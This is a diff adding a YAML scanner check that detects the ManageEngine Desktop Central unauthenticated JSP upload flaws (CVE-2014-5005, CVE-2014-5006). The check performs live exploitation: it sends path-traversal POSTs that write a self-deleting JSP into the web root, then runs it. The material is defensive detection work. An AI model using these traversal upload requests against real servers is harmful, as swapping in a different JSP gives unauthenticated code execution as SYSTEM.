@@ -1,0 +1,166 @@
+# ManageEngine Desktop Central / Desktop Central MSP v7 – v9 build 90054 —
+# unauthenticated JSP upload through two servlets that build the output path
+# from an unchecked file-name parameter:
+#   CVE-2014-5005  StatusUpdateServlet   POST /statusUpdate?actionToCall=LFU&...&fileName=../../../../../../<x>.jsp
+#   CVE-2014-5006  MDMLogUploaderServlet POST /mdm/mdmLogUploader?filename=..\..\..\webapps\DesktopCentral\<x>.jsp
+# Both land the POST body in the web application root
+# (<DC>\webapps\DesktopCentral, served at "/"), where Tomcat compiles and runs
+# a .jsp as SYSTEM. Fixed in build 90055.
+#
+# Ported from OpenVAS/Greenbone NVT
+#   2014/gb_manageengine_desktopcentral_69494.nasl
+#   (OID 1.3.6.1.4.1.25623.1.0.105084, GPL-2.0-only)
+# Exploit shape from Pedro Ribeiro's advisory (Full Disclosure 2014/Aug/88,
+# EDB-34518) and the Metasploit module
+# exploits/windows/http/desktopcentral_statusupdate_upload (EDB-34594).
+#
+# Detection (QoD 97, real exploitation, benign), once per servlet:
+#   1. POST a per-run JSP (random name) through the traversal. The JSP only
+#      prints NOCTIS<a+b>END — the sum of two per-run random numbers, so the
+#      digits never appear in the uploaded source — and then deletes its own
+#      file (application.getRealPath(servletPath).delete()).
+#   2. GET /<name>.jsp: only a server that wrote the file into the web root AND
+#      compiled/executed it returns the computed sum.
+# Each servlet gets its own file name and operands, so each finding names the
+# CVE it proved.
+#
+# Better than the NASL: the NASL only exercises the statusUpdate servlet
+# (CVE-2014-5006 is never tested), its JSP prints a fixed string that is also
+# in the uploaded source (a server that stores the file and serves it as text,
+# or reflects it, would match), and its file stays in the web root ("Please
+# delete this file"). This feed tests both servlets, keys on a computed sum and
+# leaves no file in the web root (only Tomcat's compiled copy stays in its work
+# directory, as with any JSP).
+uid: 64ea251b-c944-4f16-ae7f-d28cb93eb61e
+name: "ManageEngine Desktop Central statusUpdate / mdmLogUploader Unauthenticated JSP Upload (CVE-2014-5005, CVE-2014-5006)"
+description: |
+  Detects ManageEngine Desktop Central and Desktop Central MSP builds from v7
+  up to 9 build 90054 whose statusUpdate (LFU action) and mdm/mdmLogUploader
+  servlets write an uploaded file to a path built from an unchecked file name,
+  without authentication, allowing a JSP to be placed in the web application
+  root and executed as SYSTEM. For each servlet, the test uploads a per-run JSP
+  whose file name climbs back to the web root with "../" (statusUpdate) or
+  "..\" (mdmLogUploader), then requests it: the JSP prints the sum of two
+  random numbers and deletes itself. A finding is reported for each servlet
+  whose computed sum comes back, which proves the file was written and
+  executed; a server that refuses the upload, or stores the file without
+  running it, is not reported.
+cves: [CVE-2014-5005, CVE-2014-5006]
+cvss: 9.8
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [manageengine, desktop-central, zoho, file-upload, path-traversal, jsp, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2014-5005"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2014-5006"
+  - "https://seclists.org/fulldisclosure/2014/Aug/88"
+  - "https://www.exploit-db.com/exploits/34518"
+  - "https://www.exploit-db.com/exploits/34594"
+  - "https://www.zerodayinitiative.com/advisories/ZDI-15-006"
+  - "https://www.zerodayinitiative.com/advisories/ZDI-15-163/"
+  - "https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/windows/http/desktopcentral_statusupdate_upload.rb"
+
+steps:
+  # Per-run names and operands, one set per servlet; each marker is a sum that
+  # never appears in the uploaded source.
+  - id: gen
+    action: script
+    code: |
+      let a1 = rand_int(100000, 999999);
+      let b1 = rand_int(100000, 999999);
+      let a2 = rand_int(100000, 999999);
+      let b2 = rand_int(100000, 999999);
+      let tail = "; try { new java.io.File(application.getRealPath(request.getServletPath())).delete(); } catch (Exception e) { } %>";
+      #{
+        n1: "noctis" + rand_hex(8),
+        n2: "noctis" + rand_hex(8),
+        cid: rand_int(1000, 9999),
+        body1: "<% out.print(\"NOCTIS\" + (" + a1 + " + " + b1 + ") + \"END\")" + tail,
+        body2: "<% out.print(\"NOCTIS\" + (" + a2 + " + " + b2 + ") + \"END\")" + tail,
+        m1: "NOCTIS" + (a1 + b1) + "END",
+        m2: "NOCTIS" + (a2 + b2) + "END"
+      }
+    store_as: g
+
+  # --- CVE-2014-5005: StatusUpdateServlet (LFU action) ----------------------
+  # The upload directory sits six levels below the web root.
+  - id: upload_lfu
+    action: http_request
+    method: POST
+    path: "/statusUpdate?actionToCall=LFU&customerId={{g.cid}}&fileName=../../../../../../{{g.n1}}.jsp&configDataID=1"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    headers:
+      Content-Type: "text/html"
+    body: "{{g.body1}}"
+    store_as: up1
+
+  - id: fetch_lfu
+    action: http_request
+    method: GET
+    path: "/{{g.n1}}.jsp"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: jsp1
+
+  - id: confirm_lfu
+    action: match
+    source: jsp1.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "jsp1.status == 200 && stridx(jsp1.body, g.m1) >= 0"
+    on_match:
+      finding:
+        title: "ManageEngine Desktop Central statusUpdate Unauthenticated JSP Upload (CVE-2014-5005)"
+        cves: [CVE-2014-5005]
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "Unauthenticated POST /statusUpdate?actionToCall=LFU&customerId={{g.cid}}&fileName=../../../../../../{{g.n1}}.jsp&configDataID=1 wrote a JSP into the web root; GET /{{g.n1}}.jsp executed it and returned the computed marker {{g.m1}} (the JSP deleted itself after running)"
+        remediation: "Upgrade ManageEngine Desktop Central to 9 build 90055 or later."
+
+  # --- CVE-2014-5006: MDMLogUploaderServlet ---------------------------------
+  # Windows path separators, sent percent-encoded (%5c); three levels up from
+  # the MDM log directory is the install root.
+  - id: upload_mdm
+    action: http_request
+    method: POST
+    path: "/mdm/mdmLogUploader?filename=..%5c..%5c..%5cwebapps%5cDesktopCentral%5c{{g.n2}}.jsp"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    headers:
+      Content-Type: "text/html"
+    body: "{{g.body2}}"
+    store_as: up2
+
+  - id: fetch_mdm
+    action: http_request
+    method: GET
+    path: "/{{g.n2}}.jsp"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: jsp2
+
+  - id: confirm_mdm
+    action: match
+    source: jsp2.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "jsp2.status == 200 && stridx(jsp2.body, g.m2) >= 0"
+    on_match:
+      finding:
+        title: "ManageEngine Desktop Central mdmLogUploader Unauthenticated JSP Upload (CVE-2014-5006)"
+        cves: [CVE-2014-5006]
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "Unauthenticated POST /mdm/mdmLogUploader?filename=..\\..\\..\\webapps\\DesktopCentral\\{{g.n2}}.jsp wrote a JSP into the web root; GET /{{g.n2}}.jsp executed it and returned the computed marker {{g.m2}} (the JSP deleted itself after running)"
+        remediation: "Upgrade ManageEngine Desktop Central to 9 build 90055 or later."
